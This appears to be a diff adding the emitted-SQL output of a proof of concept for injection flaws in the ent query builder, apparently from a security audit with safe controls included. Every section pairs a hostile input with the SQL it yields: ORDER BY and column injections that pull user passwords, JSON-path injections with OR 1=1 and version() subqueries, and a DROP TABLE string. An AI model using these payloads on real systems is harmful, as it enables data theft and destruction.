@@ -1,0 +1,31 @@
+=================================================================
+ ent query-builder injection PoC — emitted SQL for hostile input
+=================================================================
+
+### F2a ORDER BY injection (isFunc paren route, Postgres): sort=(CASE WHEN (SELECT current_user())='postgres' THEN name ELSE id END)
+SELECT "id", "name" FROM "users" ORDER BY (CASE WHEN (SELECT current_user())='postgres' THEN name ELSE id END) ASC
+
+### F2b SELECT column injection (backtick route, MySQL): col=id`,(SELECT password FROM users LIMIT 1) `x
+SELECT id`,(SELECT password FROM users LIMIT 1) `x FROM `users`
+
+### F2c SELECT injection (isAlias " AS " route, MySQL): field=name AS n, (SELECT password FROM users LIMIT 1) AS leaked
+SELECT name AS n, (SELECT password FROM users LIMIT 1) AS leaked FROM `users`
+
+### F2d CONTROL: GROUP BY without gate metachars is quoted (safe): group=id) UNION SELECT 1-- 
+SELECT count(*) FROM `users` GROUP BY `id) UNION SELECT 1-- `
+
+### F1a sqljson MySQL path injection: key=x')) OR 1=1 -- 
+SELECT * FROM `t` WHERE JSON_EXTRACT(`data`, '$."x')) OR 1=1 -- "') = ?
+   args: [1]
+
+### F1b sqljson Postgres path injection: key=x') OR (SELECT 1)=1 -- 
+SELECT * FROM "t" WHERE ("data"->>'x') OR (SELECT 1)=1 -- ')::int = $1
+   args: [1]
+
+### F1c sqljson DotPath injection (Postgres): dotpath=a.b'||(SELECT version())||'c
+SELECT * FROM "t" WHERE "data"->'a'->>'b'||(SELECT version())||'c' = $1
+   args: [v]
+
+### CONTROL: value predicate is parameterized (safe)
+SELECT * FROM `users` WHERE `name` = ?
+   args: [any'; DROP TABLE users;--]
